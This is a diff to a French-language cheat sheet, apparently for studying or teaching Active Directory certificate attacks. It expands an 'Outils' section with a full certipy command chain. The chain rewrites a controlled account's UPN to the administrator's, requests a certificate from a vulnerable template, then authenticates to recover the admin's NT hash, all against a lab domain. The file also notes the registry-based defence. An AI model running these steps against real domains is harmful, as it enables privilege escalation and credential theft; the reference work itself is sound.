@@ -50,5 +50,7 @@ sections:
       - "**Parade** : niveau 2 de `StrongCertificateBindingEnforcement`, retirer le drapeau des modèles."
   - titre: Outils
     points:
-      - "`certipy account update -u utilisateur -p mdp -user pc01 -upn administrateur`"
-      - "`certipy req` puis `certipy auth -pfx` comme en ESC1"
+
+      - "Variante A (modèle schéma v1, sans extension de sécurité) : `certipy account -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -upn administrateur -user pc01 update` — l'UPN d'un compte contrôlé devient celui de l'admin."
+      - "`certipy req -k -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template ModeleVulnerable` (en `pc01`, avec son `KRB5CCNAME`) ou `certipy shadow -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -account pc01 auto` puis `certipy req -pfx pc01.pfx …` — le SAN reprend l'UPN, sans SID."
+      - "Restaurer (`-upn pc01 -user pc01 update`), puis `certipy auth -pfx pc01.pfx -dc-ip 10.0.0.10 -username administrateur -domain domaine.lab` — le KDC mappe l'UPN sur l'admin : hash NT en main."
